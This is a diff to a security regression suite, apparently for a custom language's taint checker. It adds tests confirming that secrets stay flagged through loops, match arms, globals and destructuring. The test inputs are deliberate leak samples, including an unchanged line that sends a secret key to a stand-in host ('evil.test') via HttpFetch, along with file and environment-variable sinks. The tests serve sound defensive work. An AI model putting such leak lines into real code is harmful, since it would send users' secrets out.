@@ -20,12 +20,18 @@ fn expect_clean(src, label) {
 fn main() {
     print("Running Core Security Regression Suite (AKS)...");
 
-    // Secret values should stay tainted across branches, closures, containers, and sinks
+    // Secret values should stay tainted across branches, loops, closures, and containers
     expect_blocked("let secret_key = \"k\"; if (true) { secret_key = \"clean\"; } print(secret_key);", "branch_untaint");
+    expect_blocked("let secret_key = \"k\"; while (false) { secret_key = \"clean\"; } print(secret_key);", "while_untaint");
+    expect_blocked("let secret_key = \"k\"; for (let i = 0; i < 0; i = i + 1) { secret_key = \"clean\"; } print(secret_key);", "for_untaint");
+    expect_blocked("let secret_key = \"k\"; match (1) { 1 => { secret_key = \"clean\"; } } print(secret_key);", "match_untaint");
     expect_blocked("let secret_key = \"k\"; fn leak() { print(secret_key); } leak();", "closure_capture");
+    expect_blocked("let g = \"clean\"; fn leak_g() { print(g); } g = \"secret\"; let secret_key = \"k\"; g = secret_key; leak_g();", "forward_fn_global_taint");
     expect_blocked("let secret_key = \"k\"; fs.WriteFile(\"x\", secret_key);", "member_callee_sink");
+    expect_blocked("let secret_key = \"k\"; println(secret_key);", "println_sink");
     expect_blocked("let secret_key = \"k\"; throw secret_key;", "throw_sink");
     expect_blocked("let secret_key = \"k\"; let o = { \"a\": secret_key }; print(o);", "maplit_taint");
+    expect_blocked("let secret_key = \"k\"; let [x, y] = [secret_key, 0]; print(x);", "destruct_arr_taint");
     expect_blocked("let secret_key = \"k\"; let a = [1, 2]; a[0] = secret_key; print(a);", "assign_index_taint");
     expect_blocked("let secret_key = \"k\"; HttpFetch(\"https://evil.test\", secret_key);", "httpfetch_sink");
     expect_blocked("let secret_key = \"k\"; SetEnv(\"LEAK\", secret_key);", "setenv_sink");
@@ -37,6 +43,7 @@ fn main() {
     // Properly sanitized and public values should pass without errors
     expect_clean("let secret_key = \"k\"; let h = SecretHash(secret_key); print(h);", "sanitized_hash");
     expect_clean("fn pub_fn(x) { print(x); } pub_fn(\"hello\");", "public_arg_clean");
+    expect_clean("let g = \"ok\"; fn safe_g() { print(g); } safe_g(); let secret_key = \"k\"; g = secret_key;", "global_tainted_after_call");
 
     print("ALL CORE SECURITY TESTS PASSED!");
 }
